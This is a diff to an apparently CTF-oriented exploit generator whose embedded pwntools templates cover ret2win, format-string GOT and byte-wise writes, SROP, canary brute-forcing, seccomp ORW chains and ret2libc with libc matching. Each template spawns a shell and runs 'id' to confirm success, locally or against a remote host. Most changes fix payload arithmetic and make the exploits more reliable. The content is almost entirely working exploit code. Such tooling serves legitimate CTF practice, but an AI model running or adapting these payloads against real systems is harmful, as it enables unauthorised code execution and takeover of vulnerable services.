@@ -55,13 +55,14 @@ def seccomp_check(binary):
     if "sys_number" not in text and "seccomp" not in text.lower():
         return None
     allow_execve = False
-    last_return = ""
     for line in text.splitlines():
-        if "return" in line:
-            last_return = line
         if "ALLOW" in line and ("execve" in line or "0x0000003b" in line):
             allow_execve = True
-    default_allow = "ALLOW" in last_return
+    # 默认动作是 dump 的最后一行（无条件 return）；不要取“最后一个含 return 的行”，
+    # 那可能是某条条件分支的返回
+    lines = [l for l in text.splitlines() if l.strip()]
+    last_line = lines[-1] if lines else ""
+    default_allow = "return" in last_line and "ALLOW" in last_line
     blocked = (not allow_execve) and (not default_allow)
     stage(1, "seccomp", f"execve={'blocked' if blocked else 'allowed'} "
                         f"(seccomp-tools dump)")
@@ -92,8 +93,11 @@ def recon(elf, binary=None):
 def find_target(elf, explicit=None):
     if explicit:
         m = re.fullmatch(r"([A-Za-z_][A-Za-z0-9_]*)(?:\+(\d+))?", explicit)
-        if m and m.group(1) in elf.symbols:
-            return m.group(1), int(m.group(2) or 0)
+        if not m:
+            sys.exit(f"[-] --symbol 格式错误: {explicit!r}（应为 函数名 或 函数名+偏移）")
+        if m.group(1) not in elf.symbols:
+            sys.exit(f"[-] --symbol {m.group(1)!r} 不在符号表")
+        return m.group(1), int(m.group(2) or 0)
     for name in PREFERRED:
         if name in elf.symbols and elf.symbols[name]:
             return name, 0
@@ -115,7 +119,7 @@ def find_target(elf, explicit=None):
 
 def detect_padding(binary, elf):
     reg = "rip" if elf.bits == 64 else "eip"
-    for size in (256, 512, 1024):
+    for size in (256, 512, 1024, 2048, 4096):
         pattern = cyclic(size, n=elf.bytes)
         tmp = tempfile.NamedTemporaryFile(delete=False)
         tmp.write(pattern + b"\n")
@@ -165,13 +169,19 @@ def diagnose(binary, payload, elf, expected=None):
             pass
     m = re.search(rf"{reg}\s+0x([0-9a-fA-F]+)", text)
     if not m:
-        return "no-crash", None
+        # 拿不到 rip 不等于“没触发溢出”：先确认程序是正常退出的
+        if "exited normally" in text:
+            return "no-crash", None
+        if "Program received signal" in text:
+            return "unknown", None
+        return "gdb-failed", None
     rip = int(m.group(1), 16)
     if cyclic_find(rip, n=elf.bytes) >= 0:
         return "offset", rip
     if expected is not None and rip == expected:
         return "target-reached", rip
-    if rip > 0x700000000000:
+    hi = 0x700000000000 if elf.bits == 64 else 0xf0000000
+    if rip > hi:
         return "alignment/libc", rip
     return "unknown", rip
 
@@ -346,8 +356,9 @@ def attempt(align):
         out = io.recvall(timeout=3)
         return (b"__PWNED__" in out or b"uid=" in out
                 or (SUCCESS and SUCCESS.encode() in out)
-                or bool(re.search(rb"(flag|CTF|ctfshow|DASCTF)\{{", out)))
-    except Exception:
+                or bool(re.search(rb"(?:flag|CTF|ctfshow|DASCTF)\{{[A-Za-z0-9_!:-]+\}}", out)))
+    except Exception as e:
+        log.debug(f"attempt failed: {{e!r}}")
         return False
 
 def check():
@@ -366,7 +377,10 @@ if __name__ == "__main__":
         io.sendline(build())
         io.interactive()
     elif os.environ.get("CHECK"):
-        check()
+        r = check()
+        if r is not None:
+            print("[CHECK-OK]")
+        sys.exit(0 if r is not None else 1)
     else:
         a = check()
         if a is None:
@@ -448,15 +462,22 @@ if __name__ == "__main__":
     if not elf.pie:
         log.warning("目标不是 PIE，直接用 --mode ret2win 更稳")
     if HOST:
-        io = start(); io.sendline(build()); io.interactive()
+        p = build()
+        if p is None:
+            log.failure("目标地址低 2 字节含 0x0a，无法部分覆写")
+            sys.exit(1)
+        io = start(); io.send(p); io.interactive()
     elif os.environ.get("CHECK"):
-        check()
+        r = check()
+        if r is not None:
+            print("[CHECK-OK]")
+        sys.exit(0 if r is not None else 1)
     else:
         d = check()
         if d is None:
             log.failure("部分覆写失败：确认 win 与返回点同 64KB，或改用基址泄漏")
             sys.exit(1)
-        io = start(); io.sendline(build(d)); io.interactive()
+        io = start(); io.send(build(d)); io.interactive()
 '''
 
 
@@ -620,7 +641,8 @@ def attempt(cand, keep=False):
             return True, io
         io.close()
         return ok, None
-    except Exception:
+    except Exception as e:
+        log.debug(f"attempt failed: {{e!r}}")
         try:
             io.close()
         except Exception:
@@ -660,7 +682,10 @@ if __name__ == "__main__":
         _, io = r
         io.interactive()
     elif os.environ.get("CHECK"):
-        check()
+        r = check()
+        if r is not None:
+            print("[CHECK-OK]")
+        sys.exit(0 if r is not None else 1)
     else:
         r = check(keep=True)
         if r is None:
@@ -727,7 +752,7 @@ def build(win, guard, align):
         head += p64(r) * align
     return head + p64(win)
 
-def attempt(align):
+def attempt(align, keep=False):
     io = start()
     try:
         sync(LEAK_PROMPT)
@@ -763,49 +788,50 @@ def attempt(align):
         io.send(payload)                 # 受控长度 read，不能 sendline 多写 '\n'
         out = io.recvall(timeout=3)
         ok = (SUCCESS and SUCCESS.encode() in out) or b"uid=" in out
-        ok = ok or bool(re.search(rb"(flag|CTF|ctfshow|DASCTF)\{{", out))
+        ok = ok or bool(re.search(rb"(?:flag|CTF|ctfshow|DASCTF)\{{[A-Za-z0-9_!:-]+\}}", out))
         if ok:
             log.success(f"win={{win:#x}} align={{align}}")
+        if keep and ok:
+            return io
         io.close()
         return ok
-    except Exception:
+    except Exception as e:
+        log.debug(f"attempt failed: {{e!r}}")
         try:
             io.close()
         except Exception:
             pass
         return False
 
-def check():
+def check(keep=False):
     for a in (0, 1, 2):
-        ok = attempt(a)
+        r = attempt(a, keep=keep)
+        ok = bool(r)
         print(f"[{{'OK' if ok else '--'}}] align={{a}}")
         if ok:
-            return a
+            return (a, r) if keep else a
     return None
 
 if __name__ == "__main__":
     if not elf.pie:
         log.info("非 PIE：仍可用 %N$p 泄漏，但更简单的是 ret2win")
     if HOST:
-        a = check()
-        if a is None:
+        r = check(keep=True)
+        if r is None:
             sys.exit(1)
-        io = start()
-        sync(LEAK_PROMPT)
-        idxs = [i for i in (GUARD_IDX, WIN_IDX) if i]
-        io.sendline(b".".join(b"%%%d$p" % i for i in idxs))
+        _, io = r
         io.interactive()
     elif os.environ.get("CHECK"):
-        check()
+        r = check()
+        if r is not None:
+            print("[CHECK-OK]")
+        sys.exit(0 if r is not None else 1)
     else:
-        a = check()
-        if a is None:
+        r = check(keep=True)
+        if r is None:
             log.failure("fmt 泄漏 win 失败：检查 WIN_IDX/GUARD_IDX/PADDING/GUARD_OFFSET/提示符")
             sys.exit(1)
-        io = start()
-        sync(LEAK_PROMPT)
-        idxs = [i for i in (GUARD_IDX, WIN_IDX) if i]
-        io.sendline(b".".join(b"%%%d$p" % i for i in idxs))
+        _, io = r
         io.interactive()
 '''
 
@@ -874,14 +900,15 @@ def attempt(pad, keep=False):
         out = io.recvall(timeout=3)
         ok = (b"uid=" in out or b"__PWNED__" in out
               or (SUCCESS and SUCCESS.encode() in out)
-              or bool(re.search(rb"(flag|CTF|ctfshow|DASCTF)\{{", out)))
+              or bool(re.search(rb"(?:flag|CTF|ctfshow|DASCTF)\{{[A-Za-z0-9_!:-]+\}}", out)))
         if ok:
             log.success(f"pad={{pad:#x}} first_len={{FIRST_LEN:#x}}")
         if keep and ok:
             return True, io
         io.close()
         return ok, None
-    except Exception:
+    except Exception as e:
+        log.debug(f"attempt failed: {{e!r}}")
         try:
             io.close()
         except Exception:
@@ -914,7 +941,10 @@ if __name__ == "__main__":
         _, io = r
         io.interactive()
     elif os.environ.get("CHECK"):
-        check()
+        r = check()
+        if r is not None:
+            print("[CHECK-OK]")
+        sys.exit(0 if r is not None else 1)
     else:
         r = check(keep=True)
         if r is None:
@@ -995,7 +1025,8 @@ def attempt(align):
             log.success(f"align={{align}}")
         io.close()
         return ok
-    except Exception:
+    except Exception as e:
+        log.debug(f"attempt failed: {{e!r}}")
         try:
             io.close()
         except Exception:
@@ -1017,7 +1048,10 @@ if __name__ == "__main__":
             sys.exit(1)
         io = start(); io.send(build(a)); io.interactive()
     elif os.environ.get("CHECK"):
-        check()
+        r = check()
+        if r is not None:
+            print("[CHECK-OK]")
+        sys.exit(0 if r is not None else 1)
     else:
         a = check()
         if a is None:
@@ -1086,7 +1120,7 @@ def attempt():
         out = io.recvall(timeout=3)
         ok = (b"uid=" in out or b"__PWNED__" in out
               or (SUCCESS and SUCCESS.encode() in out)
-              or bool(re.search(rb"(flag|CTF|ctfshow|DASCTF)\{{", out)))
+              or bool(re.search(rb"(?:flag|CTF|ctfshow|DASCTF)\{{[A-Za-z0-9_!:-]+\}}", out)))
         io.close()
         return ok
     except Exception as e:
@@ -1115,7 +1149,10 @@ if __name__ == "__main__":
         io.sendline(build())
         io.interactive()
     elif os.environ.get("CHECK"):
-        check()
+        ok = check()
+        if ok:
+            print("[CHECK-OK]")
+        sys.exit(0 if ok else 1)
     else:
         if not check():
             log.failure("fmt-write 失败：检查 FMT_OFFSET / 地址是否含 NUL / write_size")
@@ -1199,7 +1236,7 @@ def attempt():
         out = io.recvall(timeout=3)
         ok = (b"uid=" in out or b"__PWNED__" in out
               or (SUCCESS and SUCCESS.encode() in out)
-              or bool(re.search(rb"(flag|CTF|ctfshow|DASCTF)\{{", out)))
+              or bool(re.search(rb"(?:flag|CTF|ctfshow|DASCTF)\{{[A-Za-z0-9_!:-]+\}}", out)))
         if ok:
             log.success(f"two-stage {{FIRST_GOT_NAME}}→{{FIRST_SYM}}, "
                         f"{{SECOND_GOT_NAME}}→{{SECOND_SYM}}")
@@ -1227,7 +1264,10 @@ if __name__ == "__main__":
         sync(io); io.sendline(payload_for(SECOND_GOT_NAME, SECOND_SYM))
         io.interactive()
     elif os.environ.get("CHECK"):
-        check()
+        ok = check()
+        if ok:
+            print("[CHECK-OK]")
+        sys.exit(0 if ok else 1)
     else:
         if not check():
             log.failure("两阶段 GOT 写失败：检查 FMT_OFFSET / GOT 名称 / 提示符")
@@ -1305,7 +1345,7 @@ def doformat(io, data, first=False):
     except Exception:
         return b""
 
-def attempt():
+def attempt(keep=False):
     io = start()
     try:
         out = doformat(io, LEAK_FMT, first=True)
@@ -1335,9 +1375,11 @@ def attempt():
         out = io.recvall(timeout=3)
         ok = (b"uid=" in out or b"__PWNED__" in out
               or (SUCCESS and SUCCESS.encode() in out)
-              or bool(re.search(rb"(flag|CTF|ctfshow|DASCTF)\{{", out)))
+              or bool(re.search(rb"(?:flag|CTF|ctfshow|DASCTF)\{{[A-Za-z0-9_!:-]+\}}", out)))
         if ok:
             log.success(f"base={{base:#x}}")
+        if keep and ok:
+            return io
         io.close()
         return ok
     except Exception as e:
@@ -1348,26 +1390,27 @@ def attempt():
             pass
         return False
 
-def check():
-    ok = attempt()
+def check(keep=False):
+    ok = attempt(keep=keep)
     print(f"[{{'OK' if ok else '--'}}] fmt-menu")
     return ok
 
 if __name__ == "__main__":
     if HOST:
-        if not check():
+        io = check(keep=True)
+        if not io:
             sys.exit(1)
-        io = start()
-        doformat(io, LEAK_FMT, first=True)
         io.interactive()
     elif os.environ.get("CHECK"):
-        check()
+        ok = check()
+        if ok:
+            print("[CHECK-OK]")
+        sys.exit(0 if ok else 1)
     else:
-        if not check():
+        io = check(keep=True)
+        if not io:
             log.failure("菜单 fmt 失败：检查 MENU_PROMPT/CHOOSE/TRIGGER、LEAK_FMT、LIBC")
             sys.exit(1)
-        io = start()
-        doformat(io, LEAK_FMT, first=True)
         io.interactive()
 '''
 
@@ -1422,7 +1465,7 @@ def send(io, payload):
     except Exception:
         return b""
 
-def attempt():
+def attempt(keep=False):
     io = start()
     try:
         if PROMPT:
@@ -1482,9 +1525,11 @@ def attempt():
         out = io.recvall(timeout=3)
         ok = (b"uid=" in out or b"__PWNED__" in out
               or (SUCCESS and SUCCESS.encode() in out)
-              or bool(re.search(rb"(flag|CTF|ctfshow|DASCTF)\{{", out)))
+              or bool(re.search(rb"(?:flag|CTF|ctfshow|DASCTF)\{{[A-Za-z0-9_!:-]+\}}", out)))
         if ok:
             log.success(f"base={{base:#x}}")
+        if keep and ok:
+            return io
         io.close()
         return ok
     except Exception as e:
@@ -1495,23 +1540,28 @@ def attempt():
             pass
         return False
 
-def check():
-    ok = attempt()
+def check(keep=False):
+    ok = attempt(keep=keep)
     print(f"[{{'OK' if ok else '--'}}] fmt-bytewise")
     return ok
 
 if __name__ == "__main__":
     if HOST:
-        if not check():
+        io = check(keep=True)
+        if not io:
             sys.exit(1)
-        io = start(); io.interactive()
+        io.interactive()
     elif os.environ.get("CHECK"):
-        check()
+        ok = check()
+        if ok:
+            print("[CHECK-OK]")
+        sys.exit(0 if ok else 1)
     else:
-        if not check():
+        io = check(keep=True)
+        if not io:
             log.failure("逐字节 fmt 失败：检查 LEAK_FMT/LIBC/PTR_IDX/HALF_BASE")
             sys.exit(1)
-        io = start(); io.interactive()
+        io.interactive()
 '''
 
 
@@ -1549,7 +1599,7 @@ def start():
         return process([LOADER, "--library-path", LIBDIR, os.path.abspath(BIN)])
     return process(BIN)
 
-def attempt():
+def attempt(keep=False):
     io = start()
     try:
         if PROMPT:
@@ -1569,7 +1619,9 @@ def attempt():
         out = io.recvall(timeout=3)
         ok = (b"uid=" in out or b"__PWNED__" in out
               or (SUCCESS and SUCCESS.encode() in out)
-              or bool(re.search(rb"(flag|CTF|ctfshow|DASCTF)\{{", out)))
+              or bool(re.search(rb"(?:flag|CTF|ctfshow|DASCTF)\{{[A-Za-z0-9_!:-]+\}}", out)))
+        if keep and ok:
+            return io
         io.close()
         return ok
     except Exception as e:
@@ -1580,26 +1632,32 @@ def attempt():
             pass
         return False
 
-def check():
+def check(keep=False):
     for i in range(TRIES):
-        ok = attempt()
+        r = attempt(keep=keep)
+        ok = bool(r)
         print(f"[{{'OK' if ok else '--'}}] try={{i}}")
         if ok:
-            return True
+            return r if keep else True
     return False
 
 if __name__ == "__main__":
     if HOST:
-        if not check():
+        io = check(keep=True)
+        if not io:
             sys.exit(1)
-        io = start(); io.interactive()
+        io.interactive()
     elif os.environ.get("CHECK"):
-        check()
+        ok = check()
+        if ok:
+            print("[CHECK-OK]")
+        sys.exit(0 if ok else 1)
     else:
-        if not check():
+        io = check(keep=True)
+        if not io:
             log.failure("一行双写失败：检查 TOKEN1/TOKEN2/SEP/PROMPT")
             sys.exit(1)
-        io = start(); io.interactive()
+        io.interactive()
 '''
 
 
@@ -1661,7 +1719,7 @@ def get_leak(io, fmt, first=False):
     m = re.search(rb"0x[0-9a-fA-F]+", data or b"")
     return int(m.group(0), 16) if m else None
 
-def attempt():
+def attempt(keep=False):
     io = start()
     try:
         io.sendlineafter(NAME_PROMPT, b"qwq")
@@ -1698,12 +1756,17 @@ def attempt():
             io.sendlineafter(AGAIN_PROMPT, p)
 
         b = [system & 0xff, (system & 0xff00) >> 8, (system & 0xff0000) >> 16]
-        bb = b.copy()
-        b.sort()
+        # 按值排序但用原始下标定位：system 低 3 字节有重复值时 index() 会错位；
+        # 差值为 0 时要印 256 个字符（%0c 也会印 1 个字符，写出的值会大 1）
+        order = sorted(range(3), key=lambda i: b[i])
+        v0, v1, v2 = b[order[0]], b[order[1]], b[order[2]]
+        d0 = v0 if v0 else 256
+        d1 = (v1 - v0) % 256 or 256
+        d2 = (v2 - v1) % 256 or 256
         payload = ("%%%dc%%%d$hhn%%%dc%%%d$hhn%%%dc%%%d$hhn" % (
-            b[0], bb.index(b[0]) + BYTE_BASE,
-            b[1] - b[0], bb.index(b[1]) + BYTE_BASE,
-            b[2] - b[1], bb.index(b[2]) + BYTE_BASE,
+            d0, order[0] + BYTE_BASE,
+            d1, order[1] + BYTE_BASE,
+            d2, order[2] + BYTE_BASE,
         )).encode()
         log.info(f"final={{payload!r}}")
         io.sendlineafter(AGAIN_PROMPT, payload)
@@ -1713,9 +1776,11 @@ def attempt():
         out = io.recvall(timeout=3)
         ok = (b"uid=" in out or b"__PWNED__" in out
               or (SUCCESS and SUCCESS.encode() in out)
-              or bool(re.search(rb"(flag|CTF|ctfshow|DASCTF)\{{", out)))
+              or bool(re.search(rb"(?:flag|CTF|ctfshow|DASCTF)\{{[A-Za-z0-9_!:-]+\}}", out)))
         if ok:
             log.success(f"base={{base:#x}}")
+        if keep and ok:
+            return io
         io.close()
         return ok
     except Exception as e:
@@ -1726,23 +1791,28 @@ def attempt():
             pass
         return False
 
-def check():
-    ok = attempt()
+def check(keep=False):
+    ok = attempt(keep=keep)
     print(f"[{{'OK' if ok else '--'}}] fmt-login")
     return ok
 
 if __name__ == "__main__":
     if HOST:
-        if not check():
+        io = check(keep=True)
+        if not io:
             sys.exit(1)
-        io = start(); io.interactive()
+        io.interactive()
     elif os.environ.get("CHECK"):
-        check()
+        ok = check()
+        if ok:
+            print("[CHECK-OK]")
+        sys.exit(0 if ok else 1)
     else:
-        if not check():
+        io = check(keep=True)
+        if not io:
             log.failure("登录 fmt 失败：检查 NAME/PASS/AGAIN 提示、LEAK_FMT、LIBC")
             sys.exit(1)
-        io = start(); io.interactive()
+        io.interactive()
 '''
 
 
@@ -1775,7 +1845,7 @@ context.log_level = os.environ.get("LOG", "debug")
 def start():
     return remote(HOST, PORT) if HOST else process(BIN)
 
-def attempt():
+def attempt(keep=False):
     io = start()
     try:
         f1 = SigreturnFrame()
@@ -1797,7 +1867,8 @@ def attempt():
         f2.rip = SYSCALL
         f2.rsp = DATA
         payload2 = b"/bin/sh\x00".ljust(STAGE2_OFF, b"\x00")
-        payload2 += p64(0) + p64(POP_RAX) + p64(15) + bytes(f2)
+        # STAGE2_OFF 处首字就是返回地址：f1.rsp 指向这里，ret 后必须落在 POP_RAX
+        payload2 += p64(POP_RAX) + p64(15) + bytes(f2)
         io.send(payload2)
 
         sleep(0.3)
@@ -1805,7 +1876,9 @@ def attempt():
         out = io.recvall(timeout=3)
         ok = (b"uid=" in out or b"__PWNED__" in out
               or (SUCCESS and SUCCESS.encode() in out)
-              or bool(re.search(rb"(flag|CTF|ctfshow|DASCTF)\{{", out)))
+              or bool(re.search(rb"(?:flag|CTF|ctfshow|DASCTF)\{{[A-Za-z0-9_!:-]+\}}", out)))
+        if keep and ok:
+            return io
         io.close()
         return ok
     except Exception as e:
@@ -1816,23 +1889,28 @@ def attempt():
             pass
         return False
 
-def check():
-    ok = attempt()
+def check(keep=False):
+    ok = attempt(keep=keep)
     print(f"[{{'OK' if ok else '--'}}] srop")
     return ok
 
 if __name__ == "__main__":
     if HOST:
-        if not check():
+        io = check(keep=True)
+        if not io:
             sys.exit(1)
-        io = start(); io.interactive()
+        io.interactive()
     elif os.environ.get("CHECK"):
-        check()
+        ok = check()
+        if ok:
+            print("[CHECK-OK]")
+        sys.exit(0 if ok else 1)
     else:
-        if not check():
+        io = check(keep=True)
+        if not io:
             log.failure("SROP 失败：检查 OFFSET/POP_RAX/SYSCALL/DATA/STAGE2_OFF")
             sys.exit(1)
-        io = start(); io.interactive()
+        io.interactive()
 '''
 
 
@@ -1879,7 +1957,7 @@ def probe_offset():
             return i
     return None
 
-def exploit(off):
+def exploit(off, keep=False):
     io = start()
     if off is None:
         log.failure("没探到格式化参数偏移；程序可能不是 printf(buf) 直出")
@@ -1895,6 +1973,12 @@ def exploit(off):
     io.sendline(b"/bin/sh")
     if HOST:
         io.interactive(); return True
+    if keep:
+        # 校验但不退出 shell：只发 echo/id，拿到标记后把活连接交给 interactive()
+        sleep(0.5)
+        io.sendline(b"echo __PWNED__; id")
+        ok = b"__PWNED__" in io.recvall(timeout=3)
+        return io if ok else False
     sleep(0.5)
     io.sendline(b"echo __PWNED__; id; exit")
     return b"__PWNED__" in io.recvall(timeout=3)
@@ -1904,9 +1988,19 @@ if __name__ == "__main__":
         log.warning("PIE：GOT 地址需要基址泄漏，本模板只处理非 PIE")
     off = FMT_OFFSET or probe_offset()
     if os.environ.get("CHECK"):
-        print(f"[{{'OK' if exploit(off) else '--'}}] fmt offset={{off}}")
-    else:
+        ok = exploit(off)
+        print(f"[{{'OK' if ok else '--'}}] fmt offset={{off}}")
+        if ok:
+            print("[CHECK-OK]")
+        sys.exit(0 if ok else 1)
+    elif HOST:
         exploit(off)
+    else:
+        io = exploit(off, keep=True)
+        if not io:
+            log.failure("fmt 失败：检查 FMT_OFFSET / TARGET_GOT / TARGET_SYM")
+            sys.exit(1)
+        io.interactive()
 '''
 
 
@@ -1973,7 +2067,8 @@ def attempt(idx, align):
         io.sendline(b"echo __PWNED__; id; exit")
         out = io.recvall(timeout=2)
         return b"__PWNED__" in out or (SUCCESS and SUCCESS.encode() in out)
-    except Exception:
+    except Exception as e:
+        log.debug(f"attempt failed: {{e!r}}")
         return False
 
 def check():
@@ -1994,7 +2089,10 @@ if __name__ == "__main__":
         io.sendline(build(canary, 0))
         io.interactive()
     elif os.environ.get("CHECK"):
-        check()
+        r = check()
+        if r is not None:
+            print("[CHECK-OK]")
+        sys.exit(0 if r is not None else 1)
     else:
         r = check()
         if r is None:
@@ -2054,7 +2152,8 @@ def attempt(byte, tries=8):
             io.sendline(b"echo __PWNED__; id; exit")
             out = io.recvall(timeout=2)
             return b"__PWNED__" in out or (SUCCESS and SUCCESS.encode() in out)
-        except Exception:
+        except Exception as e:
+            log.debug(f"attempt failed: {{e!r}}")
             try: io.close()
             except Exception: pass
     return False
@@ -2083,7 +2182,10 @@ if __name__ == "__main__":
         io.send(b"A" * PADDING + canary + b"B" * 8 + p8(TARGET_BYTE))
         io.interactive()
     elif os.environ.get("CHECK"):
-        check()
+        r = check()
+        if r is not None:
+            print("[CHECK-OK]")
+        sys.exit(0 if r is not None else 1)
     else:
         b = check()
         if b is None:
@@ -2108,7 +2210,7 @@ CANARY_GOT_TEMPLATE = r'''#!/usr/bin/env python3
 #       再把 canary 改坏，函数返回时触发 __stack_chk_fail -> 目标函数
 # 前提：printf(buf) 直出；PADDING 是 buf 到 canary 的距离；FMT_IDX 是地址参数位置
 from pwn import *
-import os, sys
+import os, re, sys
 
 # ================= 可改参数 =================
 BIN = os.path.abspath(os.environ.get("BIN", sys.argv[1] if len(sys.argv) > 1 else {binary_rel!r}))
@@ -2116,6 +2218,7 @@ PADDING = int(os.environ.get("PADDING", {padding!r}))    # buf -> canary
 TARGET_SYM = {symbol!r}
 GOT_SYM = {got_sym!r}
 FMT_IDX = int(os.environ.get("FMT_IDX", {fmt_idx!r}))
+CMD = os.environ.get("CMD", {cmd!r})
 SUCCESS = os.environ.get("SUCCESS", {success!r})
 LOADER = os.environ.get("LOADER", {loader!r})
 LIBDIR = os.environ.get("LIBDIR", {libdir!r})
@@ -2160,14 +2263,26 @@ def attempt(order):
     try:
         io = start()
         io.send(payload)
+        sleep(0.3)
+        try:
+            io.sendline(CMD.encode())
+        except Exception:
+            pass
         out = io.recvall(timeout=3)
-        return (b"__PWNED__" in out or b"ctfshow{{" in out or b"flag{{" in out
+        return (b"__PWNED__" in out or b"uid=" in out
+                or bool(re.search(rb"(?:flag|CTF|ctfshow|DASCTF)\{{[A-Za-z0-9_!:-]+\}}", out))
                 or (SUCCESS and SUCCESS.encode() in out))
-    except Exception:
+    except Exception as e:
+        log.debug(f"attempt failed: {{e!r}}")
         return False
 
 def check():
-    for order in (0, 1):
+    # order 0 要求 lo >= hi（先写高 16 位），order 1 要求 hi >= lo；
+    # 不满足时 % 负数 c 会被当成标志位，写错值还不报错
+    tgt = elf.sym[TARGET_SYM]
+    hi, lo = tgt >> 16, tgt & 0xffff
+    orders = [o for o in (0, 1) if (o == 0 and lo >= hi) or (o == 1 and hi >= lo)]
+    for order in orders:
         ok = attempt(order)
         print(f"[{{'OK' if ok else '--'}}] order={{order}}")
         if ok:
@@ -2176,12 +2291,25 @@ def check():
 
 if __name__ == "__main__":
     if HOST:
-        io = start(); io.send(build(0)); io.interactive()
+        tgt = elf.sym[TARGET_SYM]
+        hi, lo = tgt >> 16, tgt & 0xffff
+        order = 0 if lo >= hi else 1
+        p = build(order)
+        if p is None:
+            log.failure("GOT 覆写 payload 超出 PADDING")
+            sys.exit(1)
+        io = start(); io.send(p); io.interactive()
     elif os.environ.get("CHECK"):
-        check()
-    elif check() is None:
-        log.failure("GOT 覆写失败：检查 PADDING / FMT_IDX / GOT_SYM")
-        sys.exit(1)
+        r = check()
+        if r is not None:
+            print("[CHECK-OK]")
+        sys.exit(0 if r is not None else 1)
+    else:
+        order = check()
+        if order is None:
+            log.failure("GOT 覆写失败：检查 PADDING / FMT_IDX / GOT_SYM")
+            sys.exit(1)
+        io = start(); io.send(build(order)); io.interactive()
 '''
 
 FORK_CANARY_TEMPLATE = r'''#!/usr/bin/env python3
@@ -2260,7 +2388,8 @@ def attempt():
         io.sendline(b"echo __PWNED__; id; exit")
         out = io.recvall(timeout=3)
         return b"__PWNED__" in out or (SUCCESS and SUCCESS.encode() in out)
-    except Exception:
+    except Exception as e:
+        log.debug(f"attempt failed: {{e!r}}")
         return False
 
 def check():
@@ -2284,7 +2413,10 @@ if __name__ == "__main__":
         io.send(b"A" * PADDING + canary + junk + ((p32 if elf.bits == 32 else p64)(elf.sym[TARGET_SYM])))
         io.interactive()
     elif os.environ.get("CHECK"):
-        check()
+        ok = check()
+        if ok:
+            print("[CHECK-OK]")
+        sys.exit(0 if ok else 1)
     elif not check():
         log.failure("fork canary 失败：检查 PADDING / LEAK_PAD / JUNK_WORDS")
         sys.exit(1)
@@ -2299,7 +2431,7 @@ ORW64_TEMPLATE = r'''#!/usr/bin/env python3
 # 链：read(0,bss,0x100) -> open(bss,0) -> read(3,bss,0x100) -> write(1,bss,0x100)
 # 前提：ELF 里能找到 pop rax/rdi/rsi/rdx; ret 和 syscall  gadget
 from pwn import *
-import os, sys
+import os, re, sys
 
 # ================= 可改参数 =================
 BIN = os.path.abspath(os.environ.get("BIN", sys.argv[1] if len(sys.argv) > 1 else {binary_rel!r}))
@@ -2372,8 +2504,9 @@ def attempt():
         sleep(0.2)
         io.send(ORW_PATH + b"\x00")     # 供链里第一个 read 写入 bss
         out = io.recvall(timeout=3)
-        return b"flag{{" in out or (SUCCESS and SUCCESS.encode() in out)
-    except Exception:
+        return bool(re.search(rb"(?:flag|CTF|ctfshow|DASCTF)\{{[A-Za-z0-9_!:-]+\}}", out)) or (SUCCESS and SUCCESS.encode() in out)
+    except Exception as e:
+        log.debug(f"attempt failed: {{e!r}}")
         return False
 
 if __name__ == "__main__":
@@ -2381,7 +2514,11 @@ if __name__ == "__main__":
         io = start(); io.send(build()); sleep(0.2)
         io.send(ORW_PATH + b"\x00"); io.interactive()
     elif os.environ.get("CHECK"):
-        print(f"[{{'OK' if attempt() else '--'}}] seccomp-orw")
+        ok = attempt()
+        print(f"[{{'OK' if ok else '--'}}] seccomp-orw")
+        if ok:
+            print("[CHECK-OK]")
+        sys.exit(0 if ok else 1)
     elif not attempt():
         log.failure("ORW 失败：确认 BSS / ORW_PATH / syscall gadget")
         sys.exit(1)
@@ -2444,6 +2581,7 @@ RET2LIBC_AUTO_TEMPLATE = r'''#!/usr/bin/env python3
 # 思路：泄漏 puts@got，用“低 12 位 + 页对齐”匹配本地 libc，再打 system
 # 注意：匹配用的是本地已有 libc 文件；远程 libc 不同时需要手工换库
 from pwn import *
+import itertools
 import os, sys
 
 # ================= 可改参数 =================
@@ -2481,7 +2619,7 @@ def _b(x):
     return x.encode().decode("unicode_escape").encode("latin1")
 
 def prelude(io):
-    for w, s in zip(PRE_WAIT, PRE_SEND):
+    for w, s in zip_longest(PRE_WAIT, PRE_SEND, fillvalue=""):
         if w:
             io.recvuntil(_b(w), timeout=5)
         if s:
@@ -2496,7 +2634,7 @@ def leak_stage(align):
     chain = [POP_RDI, PUTS_GOT, PUTS_PLT, elf.sym[MAIN]]
     return flat({{OFFSET: [RET] * align + chain}})
 
-def read_leak(io):
+def read_leak(io, puts_off):
     want = 6 if elf.bits == 64 else 4
     for _ in range(30):
         try:
@@ -2509,7 +2647,7 @@ def read_leak(io):
         if len(data) >= want:
             data = data[-want:]
             v = u64(data.ljust(8, b"\x00")) if elf.bits == 64 else u32(data)
-            if v > 0x10000 and ((v - PUTS_OFF) & 0xfff) == 0:
+            if v > 0x10000 and ((v - puts_off) & 0xfff) == 0:
                 return v
     return None
 
@@ -2522,7 +2660,7 @@ def attempt(align, path):
         io = start()
         prelude(io)
         io.sendline(leak_stage(align))
-        leak = read_leak(io)
+        leak = read_leak(io, off)
         if not leak:
             return False
         base = leak - off
@@ -2536,7 +2674,8 @@ def attempt(align, path):
         sleep(0.5)
         io.sendline(b"echo __PWNED__; id; exit")
         return b"__PWNED__" in io.recvall(timeout=3)
-    except Exception:
+    except Exception as e:
+        log.debug(f"attempt failed: {{e!r}}")
         return False
 
 def check():
@@ -2554,15 +2693,22 @@ if __name__ == "__main__":
     if HOST:
         ok = check()
         assert ok, "没有匹配到 libc"
+        libc = ELF(ok[1], checksec=False)
         io = start(); prelude(io); io.sendline(leak_stage(ok[0]))
-        leak = read_leak(io)
-        libc = ELF(ok[1], checksec=False); libc.address = leak - libc.sym["puts"]
+        leak = read_leak(io, libc.sym["puts"])
+        if leak is None:
+            log.failure("泄漏失败：没读到 puts 地址")
+            sys.exit(1)
+        libc.address = leak - libc.sym["puts"]
         binsh = next(libc.search(b"/bin/sh"))
         io.sendline(flat({{OFFSET: [RET] * (1 - (ok[0] & 1))
                                  + [POP_RDI, binsh, libc.sym["system"]]}}))
         io.interactive()
     elif os.environ.get("CHECK"):
-        check()
+        r = check()
+        if r is not None:
+            print("[CHECK-OK]")
+        sys.exit(0 if r is not None else 1)
     else:
         ok = check()
         if not ok:
@@ -2579,7 +2725,7 @@ FMT_LIBC32_TEMPLATE = r'''#!/usr/bin/env python3
 # 不要改 printf：提示符也会变成 system；改 strlen 后输入 ";cmd" 即可
 # 注意：32 位 GOT 地址（0x0804xxxx）不含空字节，sprintf 不会截断
 from pwn import *
-import os, sys
+import os, re, sys
 
 # ================= 可改参数 =================
